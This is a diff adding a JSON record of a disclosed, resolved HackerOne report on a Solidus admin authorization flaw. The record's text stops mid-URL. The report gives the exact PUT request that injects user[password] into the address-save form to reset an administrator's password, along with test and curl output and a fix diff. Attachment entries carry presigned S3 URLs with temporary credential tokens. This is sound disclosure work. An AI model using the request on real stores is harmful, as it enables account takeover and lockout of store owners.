@@ -1,0 +1,173 @@
+{
+  "id": 4180053,
+  "global_id": "Z2lkOi8vaGFja2Vyb25lL1JlcG9ydC80MTgwMDUz",
+  "url": "https://hackerone.com/reports/4180053",
+  "title": "GHSA-rw5f incomplete fix: solidus_admin address save lets user managers set an admin's password",
+  "state": "Closed",
+  "substate": "resolved",
+  "severity_rating": "medium",
+  "readable_substate": "Resolved",
+  "created_at": "2026-11-07T08:46:29.782Z",
+  "submitted_at": "2026-11-07T08:46:30.125Z",
+  "is_member_of_team?": false,
+  "is_organization_group_member?": false,
+  "is_triager?": false,
+  "reporter": {
+    "disabled": false,
+    "username": "fiskekutteren",
+    "url": "/fiskekutteren",
+    "profile_picture_urls": {
+      "small": "https://profile-photos.hackerone-user-content.com/variants/7oe61duejg6xti5r4nga7p4m6kpg/0310d38ec7d2e5369a68b98d485ef968a8332e5fbe896c6e25a8bb74657aa775"
+    },
+    "is_me?": false,
+    "cleared": false,
+    "verified": true,
+    "hackerone_triager": false,
+    "hacker_mediation": false
+  },
+  "team": {
+    "id": 40756,
+    "url": "https://hackerone.com/solidus",
+    "handle": "solidus",
+    "profile_picture_urls": {
+      "small": "https://profile-photos.hackerone-user-content.com/variants/000/040/756/3d0aa93f765f95142dcbf47831b4eea9598383a5_original./324c26e3e97dbf1b7fba89a867e5c1f98baf7f31597ec50d1667c465821fad8c",
+      "medium": "https://profile-photos.hackerone-user-content.com/variants/000/040/756/3d0aa93f765f95142dcbf47831b4eea9598383a5_original./38973c35242c194573a0be49a81d17c030b6e6db028bdb8c8ac1a88c9451beca"
+    },
+    "permissions": [],
+    "submission_state": "open",
+    "default_currency": "usd",
+    "awards_miles": false,
+    "offers_bounties": false,
+    "state": "public_mode",
+    "only_cleared_hackers": false,
+    "pentest_feature_enabled?": false,
+    "pentest_retesting_ends_at": null,
+    "profile": {
+      "name": "Solidus",
+      "twitter_handle": "solidusio",
+      "website": "http://solidus.io",
+      "about": "A free, open source Ruby on Rails eCommerce platform."
+    }
+  },
+  "has_bounty?": false,
+  "can_view_team": true,
+  "can_view_report": true,
+  "is_external_bug": false,
+  "is_published": false,
+  "is_participant": false,
+  "has_collaborators": false,
+  "submitted_by_team_member": false,
+  "submitted_with_assistant": true,
+  "stage": 4,
+  "public": true,
+  "visibility": "full",
+  "cve_ids": [],
+  "singular_disclosure_disabled": false,
+  "disclosed_at": "2026-12-04T00:18:16.412Z",
+  "bug_reporter_agreed_on_going_public_at": "2026-12-03T19:42:55.060Z",
+  "team_member_agreed_on_going_public_at": "2026-12-04T00:18:16.134Z",
+  "comments_closed?": false,
+  "facebook_team?": false,
+  "team_private?": false,
+  "vulnerability_information": "GHSA-rw5f states the boundary: \"`UserManagement` is meant to stop short of administrator access: it ... grants `:update_password` only for users without roles.\" The legacy admin enforces this by removing `password` from the permitted parameters unless `can?(:update_password, @user)`. The GHSA-rw5f fix added the same check to the users API. A third path that writes the same field was not covered: solidus_admin's address-save action, `PUT /admin/users/:id/update_addresses`. It permits `Spree::PermittedAttributes.user_attributes` (`password`, `password_confirmation`, `timezone`, `customer_metadata`) alongside the address and calls `@user.update` with no `:update_password` check. A staffer who may save addresses in solidus_admin can add `user[password]` to the address form, set the store administrator's password, and log in as the administrator.\n\n**Precondition (up front):** the shipped `UserManagement` set does not grant `:update_addresses`. With the shipped sets alone, only a superuser reaches this action, and a UserManagement staffer's save returns 403. A store is affected once it grants `:update_addresses` to a role that is not meant to be an administrator. The most likely trigger is the one-line `can :update_addresses, Spree.user_class` a store adds so its UserManagement staff can save the address forms that solidus_admin already shows them. A second affected shape is a custom role written in the style of GHSA-rw5f's own guidance (`can :manage` users, but `cannot :update_password` on users with roles). This action ignores that explicit `cannot`.\n\n## Root cause\n\n- `admin/app/controllers/solidus_admin/users_controller.rb` at 5ed0964851 (identical at v4.8.1):\n  - lines 36-51, `update_addresses`: `if @address.valid? && @user.update(user_params)`;\n  - lines 90-97, `user_params`: `params.require(:user).permit(:user_id, permitted_user_attributes, bill_address_attributes: ..., ship_address_attributes: ...)`. Nothing checks `can?(:update_password, @user)` or `can?(:update_email, @user)`;\n  - authorization is only `authorize! :update_addresses, Spree::User` (class-level, `controller_helpers/authorization.rb:20-25`). It answers \"may this staffer save addresses\", not \"may this staffer change this user's password\".\n- `core/lib/spree/permitted_attributes.rb:142`: `@@user_attributes = [:password, :password_confirmation, :timezone, customer_metadata: {}]`. solidus_auth_devise does not add `:email` here (it adds it only in its own storefront controllers), so `user[email]` is not accepted by this action. We checked this; see SCOPE below.\n- The two paths that do enforce the boundary:\n  - legacy `backend/app/controllers/spree/admin/users_controller.rb:103-119` `user_params`: lines 114-116 `unless can? :update_password, @user; attributes -= [:password, :password_confirmation]` (253641e4ec, 2019) and lines 106-108 for `:update_email`. The legacy `addresses` action (lines 60-68) uses this same `user_params`, so a legacy address save with `user[password]` saves the address and drops the password;\n  - API `api/app/controllers/spree/api/users_controller.rb:90-91`: the GHSA-rw5f fix (f02094baf2, \"Guard password changes in users API\").\n- `core/app/models/spree/permission_sets/user_management.rb:30-35`: `can :update_email` / `can :update_password, Spree.user_class do |user| user.spree_roles.none? end`. This is the rule that the legacy controller and the API honour, and that solidus_admin's address save does not consult.\n\nThis is not the class-level authorization issue of GHSA-hmf2. The staffer is legitimately allowed `:update_addresses` on the target, and the address write itself is intended. The defect is that the action also accepts a credential field without the field-level guard every other path applies.\n\n## Precondition, stated plainly\n\n- A default install defines only `admin` and `default` roles and is **not affected** (the same is true of GHSA-rw5f).\n- With the shipped `UserManagement` set alone, `PUT /admin/users/:id/update_addresses` returns **403**. We tested this (PRECONDITION example and transcript step 16).\n- Why a store adds the grant: solidus_admin's addresses page (`admin/app/components/solidus_admin/users/addresses/component.html.erb:18-34`) renders the billing and shipping edit forms and their **Update** buttons to anyone with `:addresses`, which UserManagement (and read-only UserDisplay) hold. The legacy admin lets UserManagement save addresses, because its `addresses` action is authorized as `:addresses`. In solidus_admin the same staffer sees the forms and gets a 403 on save. A store that moves its user-management staff to the new admin and wants to keep address editing working adds `can :update_addresses, Spree.user_class`. Nothing in that grant mentions passwords, and nothing in the action suggests that the grant includes them.\n- Second shape: `can :manage, Spree.user_class` plus `cannot [:update_password, :update_email, :destroy], Spree.user_class { |u| u.spree_roles.any? }`, i.e. a role that explicitly removes password changes on staff accounts. That `cannot` is enforced by the legacy update (control, password unchanged) and ignored by `update_addresses` (password changed). We tested this in the BUG alt example.\n- Attacker: an authenticated back-office user holding such a role. Victim: any user with a role, including `admin`. Ids are not a barrier: the staffer's own `GET /admin/users` lists every user and their roles.\n\n## Steps to reproduce\n\nThis is a local, self-hosted repro only. Nothing was sent to any solidus.io host or live store.\n\nSetup: solidus `main` 5ed0964851 (and separately v4.8.1) with solidus_auth_devise 4c9395c. Specs run in auth_devise's own dummy app (`Spree.user_class = \"Spree::User\"`, Devise), with solidus_admin mounted at `/admin` by `bin/rails g solidus_admin:install` (alpha features off), Rails 7.2.3, CSRF protection on, and real `POST /admin/login`. The raw-HTTP capture used the same app in the development environment, served by Puma in our own container on `127.0.0.1:3230`.\n\nRoles (the precondition):\n\n```ruby\n# app/models/store_user_addresses.rb\nclass StoreUserAddresses < Spree::PermissionSets::Base\n  def activate!\n    can :update_addresses, Spree.user_class\n  end\nend\n\n# config/initializers/spree.rb\nSpree.config do |config|\n  config.roles.assign_permissions :user_manager, [\"Spree::PermissionSets::UserManagement\", \"StoreUserAddresses\"]\nend\n```\n\nAccounts: `admin@example.com` (id 1, role `admin`), `staff@example.com` (id 2, role `user_manager`), `customer@example.com` (id 4, no role).\n\n1. Log in as `staff@example.com` at `/admin/login`. `GET /admin/stores` returns **403**, so the staffer is not an administrator.\n2. `GET /admin/users/1/addresses` (solidus_admin) returns 200 and renders `<form ... action=\"/admin/users/1/update_addresses\" ...>` for billing and shipping. Take the CSRF token from this page.\n3. Send the shipping-address form with two extra fields:\n\n```\nPUT /admin/users/1/update_addresses HTTP/1.1\nHost: 127.0.0.1:3230\nContent-Type: application/x-www-form-urlencoded\nCookie: _dummy_session=<staff session>\n\nauthenticity_token=<token>&user[ship_address_attributes][name]=Store+Owner&user[ship_address_attributes][address1]=5+Takeover+Ave\n&user[ship_address_attributes][city]=Albany&user[ship_address_attributes][zipcode]=12207&user[ship_address_attributes][phone]=555-0100\n&user[ship_address_attributes][country_id]=233&user[ship_address_attributes][state_id]=3471\n&user[password]=pwned-by-staff&user[password_confirmation]=pwned-by-staff\n```\n\n   Response: `200 OK`, \"Shipping Address has been successfully updated.\" DB read-back (fresh process): `admin ... roles=[\"admin\"] ship_address1=\"5 Takeover Ave\" password_is_original=false password_is_attacker_set(pwned-by-staff)=true`.\n4. In a fresh session, log in as `admin@example.com` / `pwned-by-staff`: `302 → /admin`. `GET /admin/stores` → **200** (`SolidusAdmin::StoresController#index`). `GET /admin/users` → 200. The attacker is now the store administrator.\n5. The real administrator's original password now fails (\"Invalid email or password\"), so the administrator is locked out.\n\nControls:\n\n- **CONTROL 1 (same staffer, same grant, legacy admin):** `PUT /admin/users/1/addresses?solidus_admin=false` with the same body → 200 \"Account updated\". The address is saved (`ship_address1=\"2 Legacy Rd\"`), but the **password is unchanged** (`password_is_original=true`). The legacy `PUT /admin/users/1` with `user[password]` also leaves it unchanged.\n- **CONTROL 2 (by design):** for the role-less `customer@example.com`, the same staffer may set the password through either admin. UserManagement grants `:update_password` for users without roles. The guard concerns users with roles, and only solidus_admin's address save drops it.\n- **PRECONDITION:** `umonly@example.com` (shipped UserManagement only) sees the same Update forms, but its save returns **403** and the DB is unchanged.\n- **SCOPE (no overclaim):** `user[email]=attacker@evil.test`, `user[spree_role_ids][]=` and `user[role_ids][]=` sent through `update_addresses` are not permitted. The admin's email and roles stay unchanged, and the staffer cannot add `admin` to its own roles this way. The bug is the password only.\n- **Negative check:** with the fix from \"Suggested remediation\" applied to `main`, exactly the two BUG examples fail and all five other examples still pass (2 seeds).\n\n## Proof of concept\n\nRequest spec `1_r32_update_addresses_password_spec.rb` (7 examples) runs through the full Rack stack: real Devise login, CSRF on, tokens read from the actor's own pages, no `current_user` stubbing. Each write is checked with a fresh, uncached DB read. Each BUG example fails when the bug is absent. Results: `main` 7/7 and v4.8.1 7/7, each on two seeds. With the fix applied, 5/7 pass and the 2 BUG examples fail.\n\nKey lines (main, from `2_spec_output_main_v4.8.1_patched.txt`):\n\n```\n=== BUG solidus_admin update_addresses, um_addr staffer -> admin\n  staffer's own GET /admin/stores -> 403 [SolidusAdmin::StoresController#index] (admin-only page, staffer is denied)\n  GET /admin/users/1/addresses -> 200 [SolidusAdmin::UsersController#addresses] update_form_rendered=true\n  PUT /admin/users/1/update_addresses (ship_address_attributes + user[password]) -> 200 [SolidusAdmin::UsersController#update_addresses] DB: ship=\"5 Takeover Ave\" password_changed=true original_still_valid=false roles=[\"admin\"]\n  real admin (ORIGINAL password) then GET /admin/stores -> 302 http://www.example.com/unauthorized [SolidusAdmin::StoresController#index] (locked out)\n  POST /admin/login boss@example.com -> 302 http://www.example.com/admin [Spree::Admin::UserSessionsController#create]\n  attacker, fresh session as boss@example.com with the attacker-set password: GET /admin/stores -> 200 [SolidusAdmin::StoresController#index]\n=== CONTROL 1 legacy backend addresses action, um_addr staffer -> admin\n  [legacy] PUT /admin/users/1/addresses (+password) -> 200 [Spree::Admin::UsersController#addresses] DB: ship=\"2 Legacy Rd\" password_changed=false original_still_valid=true\n=== BUG alt support_manage (can :manage users, cannot :update_password/:update_email/:destroy on role holders) -> admin\n  ability: can?(:update_password, boss)=false can?(:update_addresses, boss)=true\n  [legacy] PUT /admin/users/1 (+password) -> 302 [Spree::Admin::UsersController#update] DB: password_changed=false\n  [sadmin] PUT /admin/users/1/update_addresses (+password) -> 200 [SolidusAdmin::UsersController#update_addresses] DB: password_changed=true\n=== PRECONDITION shipped UserManagement (role um)\n  PUT /admin/users/1/update_addresses (+password) -> 403 [SolidusAdmin::UsersController#update_addresses] DB: password_changed=false ship=\"1 Admin St\"\n=== SCOPE email / roles through update_addresses\n  PUT /admin/users/1/update_addresses (+email, +empty spree_role_ids/role_ids) -> 200 [...] DB: email=\"boss@example.com\" roles=[\"admin\"]\n```\n\nThe v4.8.1 run (solidus 4.8.1, solidus_admin 0.4.0) gives the same lines.\n\nRaw HTTP (`3_raw_http_transcript.txt`, curl against the loopback sandbox, steps 1-16, with a fresh-process DB read-back after each write and the server's Rails log at the end):\n\n```\n### 6. PUT /admin/users/1/update_addresses (solidus_admin)\nHTTP/1.1 200 OK\n  [text] Shipping Address has been successfully updated.\n# [DB READ-BACK after ATTACK] admin id=1 email=admin@example.com roles=[\"admin\"] ship_address1=\"5 Takeover Ave\" password_is_original(admin-original-pw1)=false password_is_attacker_set(pwned-by-staff)=true\n### 8. POST /admin/login (admin@example.com, ORIGINAL password)   -> HTTP/1.1 200 OK  \"Invalid email or password.\"\n### 10. POST /admin/login (admin@example.com, attacker-set password) -> HTTP/1.1 302 Found  location: http://127.0.0.1:3230/admin\n### 11. GET /admin/stores as admin@example.com                     -> HTTP/1.1 200 OK\nRails log:  Processing by SolidusAdmin::UsersController#update_addresses as HTML\n            Parameters: {\"authenticity_token\" => \"[FILTERED]\", \"user\" => {\"ship_address_attributes\" => {...}, \"password\" => \"[FILTERED]\", \"password_confirmation\" => \"[FILTERED]\"}, \"id\" => \"1\"}\n            Completed 200 OK\n```\n\nSession cookies and CSRF tokens in the transcript belong to the throwaway loopback sandbox and are redacted.\n\n### Evidence (attached)\n\n1. `1_r32_update_addresses_password_spec.rb`: the request spec (7 examples: env/ability, PRECONDITION, CONTROL 1, CONTROL 2, BUG, BUG alt, SCOPE).\n2. `2_spec_output_main_v4.8.1_patched.txt`: rspec output and the spec's per-request log for `main`, v4.8.1, and `main` with the fix applied (negative check, with the diff), 2 seeds each.\n3. `3_raw_http_transcript.txt`: raw curl transcript against the loopback sandbox: the staffer's 403 on `/admin/stores`, the addresses page, CONTROL 1 (legacy, password dropped), the ATTACK, the admin's original-password lockout, the attacker's login as admin reaching `/admin/stores` and `/admin/users`, and the shipped-UserManagement 403. It includes a fresh-process DB read-back after each write and the server's Rails log.\n4. `4_solidus_r33_update_addresses_password_vulnerable.mp4`: video on the same loopback sandbox (`main`, solidus_admin). The `user_manager` staffer is denied on `/admin/stores`, then opens the admin's Addresses page in solidus_admin, edits the shipping address and adds `user[password]` / `user[password_confirmation]` = `pwned-by-staff` to the form (shown as red, hand-added fields), and clicks the page's own Update. Network > Payload shows the two password fields (red) in `PUT /admin/users/1/update_addresses`, and the server answers `200` \"Shipping Address has been successfully updated\". A fresh login as `admin@example.com` with `pwned-by-staff` succeeds and `/admin/stores` returns `200`. The admin's original password is then rejected (\"Invalid email or password\").\n5. `5_solidus_r33_update_addresses_password_control_legacy.mp4`: the control. The same staffer, grant and injected fields go through the legacy backend address save (`PUT /admin/users/1/addresses`), which answers `200` \"Account updated\" but drops the password. A login with `pwned-by-staff` fails, and the original password still works.\n\nMore available on request.\n\n## Impact\n\nOn an affected store, a back-office user whose role is meant to stop short of administrator access becomes a full administrator. They set the `admin` user's password and log in as that user. This gives them everything GHSA-rw5f lists: all customer data and order history, payment-method configuration and store settings, plus control over roles. The legitimate administrator is locked out until someone resets the password out of band. The same request works against any other staff account (any user with a role).\n\nThis is proportionate, not default-config: a store must have granted `:update_addresses`, or `:manage` with a `cannot :update_password` exclusion, to a non-admin role. With the shipped permission sets only a superuser reaches the action. That is why we score `AC:H` rather than GHSA-rw5f's `AC:L`. The impact once reached is the same as GHSA-rw5f, and an operator who applied GHSA-rw5f's patch or followed its guidance has no reason to expect that granting an address-save permission also grants password changes. The `email` and role parameters are not accepted, so the takeover is via the password only.\n\n## Suggested remediation\n\nApply the same field-level guard the legacy controller and the patched API use. The diff we tested (negative check above):\n\n```diff\n     def user_params\n+      attributes = permitted_user_attributes\n+      attributes -= [:password, :password_confirmation] unless can?(:update_password, @user)\n+\n       params.require(:user).permit(\n         :user_id,\n-        permitted_user_attributes,\n+        attributes,\n         bill_address_attributes: permitted_address_attributes,\n         ship_address_attributes: permitted_address_attributes\n       )\n```\n\nAlternatively, drop `permitted_user_attributes` from this action entirely, since an address-save endpoint has no need for `password`, `timezone` or `customer_metadata`. If `:email` is ever added to `PermittedAttributes.user_attributes` (for example by an auth extension), the same check for `:update_email` is needed. Granting `:update_addresses` to `UserManagement`, which would make the new admin match the legacy one, should wait until this fix is in, because otherwise it would make the issue reachable on any store that assigns UserManagement.",
+  "weakness": {
+    "id": 128,
+    "name": "Incorrect Authorization"
+  },
+  "original_report_id": null,
+  "original_report_url": null,
+  "attachments": [
+    {
+      "id": 7210524,
+      "file_name": "1_r32_update_addresses_password_spec.rb",
+      "expiring_url": "https://hackerone-us-west-2-production-attachments.s3.us-west-2.amazonaws.com/a2v4jspnh5d3rd2ifliafnjmcjrh?response-content-disposition=attachment%3B%20filename%3D%221_r32_update_addresses_password_spec.rb%22%3B%20filename%2A%3DUTF-8%27%271_r32_update_addresses_password_spec.rb&response-content-type=application%2Fx-ruby&X-Amz-Algorithm=AWS4-HMAC-SHA256&X-Amz-Credential=ASIAQGK6FURQWOKJCKRI%2F20261204%2Fus-west-2%2Fs3%2Faws4_request&X-Amz-Date=20261204T085023Z&X-Amz-Expires=3600&X-Amz-Security-Token=IQoJb3JpZ2luX2VjELD%2F%2F%2F%2F%2F%2F%2F%2F%2F%2FwEaCXVzLXdlc3QtMiJGMEQCIBdlikCn7jaU2YZq2Ho5YOv6x6YwI1OTLJ8Yph5whUlBAiBQJNrqoCuR0N7YUg1RLnfkyDSrN7iXtgveImNcLB7bpiqxBQh5EAMaDDAxMzYxOTI3NDg0OSIMPtKP9X%2BR5TvmBa3pKo4Fi9%2FZzd%2B5Drc18eOnMagvXz1q8VH6AF5UTpAyIWIeyb%2B8lTTB1nStHBTPdvGu2c8R7JXbH37yX0PwIEjnheAeSSDlL75lpRDoolsD%2BsX32ctL1eXlBkW0n0frQPqXtgXh7FiWwiK%2BFhOziIgvkBLLz1kw%2BXSDSJSuKPgPl6NVZNWIfU%2BqalhAlaTde%2FZkJDrNuJCHP07MtC9%2BAcrj996U2Xl5GdFrxj2qsrD8iPAePU%2FAmHNEfHiV0x0oFfR0XBBPFKPLRrsE0TEt8qatUZLZWtxszeWkZzBGvyMnb5S0mR3M0isN0ZpUkaY1u4LOaJQIkPdhdOF%2B%2BXOaopHlgMAKLt6j7z6A88aFibYwt%2FzYxejvOWxE0qnP4wEjiMb9qgCHqsdItRkbApmWrrT%2BpJdbb3BHp8Q6MnCKL%2FSNPOgEIBJELHKZ%2FaRBXhQZWs8fdNkl68rKd8usN93plOM%2FBo%2B0AiWR5F%2FiPtofZClwkI2GpyoVY5iFYqeYPfH12c9OSVdXUt4FcWAXr5K11bs1jptd%2FG5OwUGDMYFeLMMgTmvhkCLruWTP3RGAq6IDyPiQ9nMZ9jaWh0L7TsFEFt6QUcJxJa0ceynhcGgIsUIj9LcOJ%2BHNnuiY%2F9WznKZepAPi%2BL7pOLa19O9FxaxqrUAivO284woxvrfd0n5d1ezvHbFTaA28PC%2Fzgn1nbuwFnOdYF%2BybGnIt4zpv4g6UdBIEVqt7zq%2FYaiOcLHj1NGnF%2BPML7QhtuT38pZNfqCjBik6%2FGvQytV9sIh%2B3nLk6Buscaw6tQbzGqMBtB2jwihRswBjEVPTRbpcbXttapFtOCnrZmfFF0WPRlCSfbrU5KGYcPM6eirAE5e7PNZOHE002n8cAML7YydgGOrIBQA6B5N7eqVCUD5rQCz634zNan8ShX3F085jiY9ma3rK0veGqLQj8mdaHym3CjLNQJlqEWdlMQiVqTOCyIhSU%2Fu6GlcnC0hcq9PuNMrbDKTUJqLVxEItGJLexqW5tdhuwftA8I9EyptgJOuW4pP80NwA2xsWPzGk0TiI2LoFfhFpplXFHnDbPWFIoTj3oaREWTWwHbxCRcv4poojPDBnms0eePoltARauDfhczHs587F56Q%3D%3D&X-Amz-SignedHeaders=host&X-Amz-Signature=774e304f0d6570b190bfe63b5215ec25b9fb1a06e674b9efe1f427849acf9542",
+      "file_size": 14704,
+      "type": "application/x-ruby",
+      "moderated": null
+    },
+    {
+      "id": 7210525,
+      "file_name": "2_spec_output_main_v4.8.1_patched.txt",
+      "expiring_url": "https://hackerone-us-west-2-production-attachments.s3.us-west-2.amazonaws.com/mi25862evgz5jkl37ial8qzk0rww?response-content-disposition=attachment%3B%20filename%3D%222_spec_output_main_v4.8.1_patched.txt%22%3B%20filename%2A%3DUTF-8%27%272_spec_output_main_v4.8.1_patched.txt&response-content-type=text%2Fplain&X-Amz-Algorithm=AWS4-HMAC-SHA256&X-Amz-Credential=ASIAQGK6FURQWOKJCKRI%2F20261204%2Fus-west-2%2Fs3%2Faws4_request&X-Amz-Date=20261204T085023Z&X-Amz-Expires=3600&X-Amz-Security-Token=IQoJb3JpZ2luX2VjELD%2F%2F%2F%2F%2F%2F%2F%2F%2F%2FwEaCXVzLXdlc3QtMiJGMEQCIBdlikCn7jaU2YZq2Ho5YOv6x6YwI1OTLJ8Yph5whUlBAiBQJNrqoCuR0N7YUg1RLnfkyDSrN7iXtgveImNcLB7bpiqxBQh5EAMaDDAxMzYxOTI3NDg0OSIMPtKP9X%2BR5TvmBa3pKo4Fi9%2FZzd%2B5Drc18eOnMagvXz1q8VH6AF5UTpAyIWIeyb%2B8lTTB1nStHBTPdvGu2c8R7JXbH37yX0PwIEjnheAeSSDlL75lpRDoolsD%2BsX32ctL1eXlBkW0n0frQPqXtgXh7FiWwiK%2BFhOziIgvkBLLz1kw%2BXSDSJSuKPgPl6NVZNWIfU%2BqalhAlaTde%2FZkJDrNuJCHP07MtC9%2BAcrj996U2Xl5GdFrxj2qsrD8iPAePU%2FAmHNEfHiV0x0oFfR0XBBPFKPLRrsE0TEt8qatUZLZWtxszeWkZzBGvyMnb5S0mR3M0isN0ZpUkaY1u4LOaJQIkPdhdOF%2B%2BXOaopHlgMAKLt6j7z6A88aFibYwt%2FzYxejvOWxE0qnP4wEjiMb9qgCHqsdItRkbApmWrrT%2BpJdbb3BHp8Q6MnCKL%2FSNPOgEIBJELHKZ%2FaRBXhQZWs8fdNkl68rKd8usN93plOM%2FBo%2B0AiWR5F%2FiPtofZClwkI2GpyoVY5iFYqeYPfH12c9OSVdXUt4FcWAXr5K11bs1jptd%2FG5OwUGDMYFeLMMgTmvhkCLruWTP3RGAq6IDyPiQ9nMZ9jaWh0L7TsFEFt6QUcJxJa0ceynhcGgIsUIj9LcOJ%2BHNnuiY%2F9WznKZepAPi%2BL7pOLa19O9FxaxqrUAivO284woxvrfd0n5d1ezvHbFTaA28PC%2Fzgn1nbuwFnOdYF%2BybGnIt4zpv4g6UdBIEVqt7zq%2FYaiOcLHj1NGnF%2BPML7QhtuT38pZNfqCjBik6%2FGvQytV9sIh%2B3nLk6Buscaw6tQbzGqMBtB2jwihRswBjEVPTRbpcbXttapFtOCnrZmfFF0WPRlCSfbrU5KGYcPM6eirAE5e7PNZOHE002n8cAML7YydgGOrIBQA6B5N7eqVCUD5rQCz634zNan8ShX3F085jiY9ma3rK0veGqLQj8mdaHym3CjLNQJlqEWdlMQiVqTOCyIhSU%2Fu6GlcnC0hcq9PuNMrbDKTUJqLVxEItGJLexqW5tdhuwftA8I9EyptgJOuW4pP80NwA2xsWPzGk0TiI2LoFfhFpplXFHnDbPWFIoTj3oaREWTWwHbxCRcv4poojPDBnms0eePoltARauDfhczHs587F56Q%3D%3D&X-Amz-SignedHeaders=host&X-Amz-Signature=9d1c0938c1ccaa474150effd9a7d9e31049e1efa46d9f450ce2cea8ceb17eecd",
+      "file_size": 39764,
+      "type": "text/plain",
+      "moderated": null
+    },
+    {
+      "id": 7210526,
+      "file_name": "3_raw_http_transcript.txt",
+      "expiring_url": "https://hackerone-us-west-2-production-attachments.s3.us-west-2.amazonaws.com/cgr17kpb7pkpe8tqn8s48kau7pgz?response-content-disposition=attachment%3B%20filename%3D%223_raw_http_transcript.txt%22%3B%20filename%2A%3DUTF-8%27%273_raw_http_transcript.txt&response-content-type=text%2Fplain&X-Amz-Algorithm=AWS4-HMAC-SHA256&X-Amz-Credential=ASIAQGK6FURQWOKJCKRI%2F20261204%2Fus-west-2%2Fs3%2Faws4_request&X-Amz-Date=20261204T085023Z&X-Amz-Expires=3600&X-Amz-Security-Token=IQoJb3JpZ2luX2VjELD%2F%2F%2F%2F%2F%2F%2F%2F%2F%2FwEaCXVzLXdlc3QtMiJGMEQCIBdlikCn7jaU2YZq2Ho5YOv6x6YwI1OTLJ8Yph5whUlBAiBQJNrqoCuR0N7YUg1RLnfkyDSrN7iXtgveImNcLB7bpiqxBQh5EAMaDDAxMzYxOTI3NDg0OSIMPtKP9X%2BR5TvmBa3pKo4Fi9%2FZzd%2B5Drc18eOnMagvXz1q8VH6AF5UTpAyIWIeyb%2B8lTTB1nStHBTPdvGu2c8R7JXbH37yX0PwIEjnheAeSSDlL75lpRDoolsD%2BsX32ctL1eXlBkW0n0frQPqXtgXh7FiWwiK%2BFhOziIgvkBLLz1kw%2BXSDSJSuKPgPl6NVZNWIfU%2BqalhAlaTde%2FZkJDrNuJCHP07MtC9%2BAcrj996U2Xl5GdFrxj2qsrD8iPAePU%2FAmHNEfHiV0x0oFfR0XBBPFKPLRrsE0TEt8qatUZLZWtxszeWkZzBGvyMnb5S0mR3M0isN0ZpUkaY1u4LOaJQIkPdhdOF%2B%2BXOaopHlgMAKLt6j7z6A88aFibYwt%2FzYxejvOWxE0qnP4wEjiMb9qgCHqsdItRkbApmWrrT%2BpJdbb3BHp8Q6MnCKL%2FSNPOgEIBJELHKZ%2FaRBXhQZWs8fdNkl68rKd8usN93plOM%2FBo%2B0AiWR5F%2FiPtofZClwkI2GpyoVY5iFYqeYPfH12c9OSVdXUt4FcWAXr5K11bs1jptd%2FG5OwUGDMYFeLMMgTmvhkCLruWTP3RGAq6IDyPiQ9nMZ9jaWh0L7TsFEFt6QUcJxJa0ceynhcGgIsUIj9LcOJ%2BHNnuiY%2F9WznKZepAPi%2BL7pOLa19O9FxaxqrUAivO284woxvrfd0n5d1ezvHbFTaA28PC%2Fzgn1nbuwFnOdYF%2BybGnIt4zpv4g6UdBIEVqt7zq%2FYaiOcLHj1NGnF%2BPML7QhtuT38pZNfqCjBik6%2FGvQytV9sIh%2B3nLk6Buscaw6tQbzGqMBtB2jwihRswBjEVPTRbpcbXttapFtOCnrZmfFF0WPRlCSfbrU5KGYcPM6eirAE5e7PNZOHE002n8cAML7YydgGOrIBQA6B5N7eqVCUD5rQCz634zNan8ShX3F085jiY9ma3rK0veGqLQj8mdaHym3CjLNQJlqEWdlMQiVqTOCyIhSU%2Fu6GlcnC0hcq9PuNMrbDKTUJqLVxEItGJLexqW5tdhuwftA8I9EyptgJOuW4pP80NwA2xsWPzGk0TiI2LoFfhFpplXFHnDbPWFIoTj3oaREWTWwHbxCRcv4poojPDBnms0eePoltARauDfhczHs587F56Q%3D%3D&X-Amz-SignedHeaders=host&X-Amz-Signature=0e36c0e181fbdf6cd84c0ee47c61c40b6721d3615c03e89a359af3e70090aaa0",
+      "file_size": 24659,
+      "type": "text/plain",
+      "moderated": null
+    },
+    {
+      "id": 7210527,
+      "file_name": "4_solidus_r33_update_addresses_password_vulnerable.mp4",
+      "expiring_url": "https://hackerone-us-west-2-production-attachments.s3.us-west-2.amazonaws.com/gpilq9yc2lqsccg2tihepod2svj7?response-content-disposition=attachment%3B%20filename%3D%224_solidus_r33_update_addresses_password_vulnerable.mp4%22%3B%20filename%2A%3DUTF-8%27%274_solidus_r33_update_addresses_password_vulnerable.mp4&response-content-type=video%2Fmp4&X-Amz-Algorithm=AWS4-HMAC-SHA256&X-Amz-Credential=ASIAQGK6FURQWOKJCKRI%2F20261204%2Fus-west-2%2Fs3%2Faws4_request&X-Amz-Date=20261204T085023Z&X-Amz-Expires=3600&X-Amz-Security-Token=IQoJb3JpZ2luX2VjELD%2F%2F%2F%2F%2F%2F%2F%2F%2F%2FwEaCXVzLXdlc3QtMiJGMEQCIBdlikCn7jaU2YZq2Ho5YOv6x6YwI1OTLJ8Yph5whUlBAiBQJNrqoCuR0N7YUg1RLnfkyDSrN7iXtgveImNcLB7bpiqxBQh5EAMaDDAxMzYxOTI3NDg0OSIMPtKP9X%2BR5TvmBa3pKo4Fi9%2FZzd%2B5Drc18eOnMagvXz1q8VH6AF5UTpAyIWIeyb%2B8lTTB1nStHBTPdvGu2c8R7JXbH37yX0PwIEjnheAeSSDlL75lpRDoolsD%2BsX32ctL1eXlBkW0n0frQPqXtgXh7FiWwiK%2BFhOziIgvkBLLz1kw%2BXSDSJSuKPgPl6NVZNWIfU%2BqalhAlaTde%2FZkJDrNuJCHP07MtC9%2BAcrj996U2Xl5GdFrxj2qsrD8iPAePU%2FAmHNEfHiV0x0oFfR0XBBPFKPLRrsE0TEt8qatUZLZWtxszeWkZzBGvyMnb5S0mR3M0isN0ZpUkaY1u4LOaJQIkPdhdOF%2B%2BXOaopHlgMAKLt6j7z6A88aFibYwt%2FzYxejvOWxE0qnP4wEjiMb9qgCHqsdItRkbApmWrrT%2BpJdbb3BHp8Q6MnCKL%2FSNPOgEIBJELHKZ%2FaRBXhQZWs8fdNkl68rKd8usN93plOM%2FBo%2B0AiWR5F%2FiPtofZClwkI2GpyoVY5iFYqeYPfH12c9OSVdXUt4FcWAXr5K11bs1jptd%2FG5OwUGDMYFeLMMgTmvhkCLruWTP3RGAq6IDyPiQ9nMZ9jaWh0L7TsFEFt6QUcJxJa0ceynhcGgIsUIj9LcOJ%2BHNnuiY%2F9WznKZepAPi%2BL7pOLa19O9FxaxqrUAivO284woxvrfd0n5d1ezvHbFTaA28PC%2Fzgn1nbuwFnOdYF%2BybGnIt4zpv4g6